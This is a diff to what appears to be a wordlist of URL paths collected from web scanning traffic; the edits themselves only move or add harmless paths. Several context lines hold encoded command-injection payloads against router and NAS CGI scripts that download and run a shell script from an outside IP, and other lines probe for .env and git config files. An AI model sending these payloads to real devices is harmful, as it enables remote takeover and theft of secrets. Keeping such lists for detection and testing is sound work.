@@ -9416,6 +9416,7 @@ wordpress/wp-json/batch/v1
 work/.env
 workers/.env
 workflow/.git/config
+workplace/
 workspace/%2eenv
 workspace/drupal/.env
 workspaces/_
@@ -11347,6 +11348,7 @@ cgi-bin/ViewLog.asp
 cgi-bin/account_mgr.cgi_cmd=cgi_user_add_group=%27%3Bwget%20-qO%20%2Ftmp%2Fl%20http%3A%2F%2F185.242.3.103%2F%3Bsh%20%2Ftmp%2Fl%3B%27
 cgi-bin/c
 cgi-bin/luci/_stok=/expert/maintenance/diagnostic/nslookup_nslookup_button=nslookup_button_ping_ip=google.ca%3B%20wget%20-qO%20%2Ftmp%2Fl%20http%3A%2F%2F185.242.3.103%2F%3Bsh%20%2Ftmp%2Fl_server_ip=
+cgi-bin/luci/api/env
 cgi-bin/nas_sharing.cgi_user=messagebus_passwd=_cmd=15_system=aWQ=
 cgi-bin/nas_sharing.cgi_user=messagebus_passwd=_cmd=15_system=d2dldCAtcU8gL3RtcC9sIGh0dHA6Ly8xODUuMjQyLjMuMTAzLztzaCAvdG1wL2w%3D
 cgi-bin/network_tools
@@ -13259,7 +13261,6 @@ worker/.env_v=9HID5
 workers/.env_v=GLAPe
 workflow/%2eenv_v=s6Jih
 workflow/.env_v=s6Jih
-workplace/
 wp-admin.zip
 wp-admin/admin-ajax.php_action=ecsload
 wp-admin/admin-ajax.php_action=eventon_upload_file
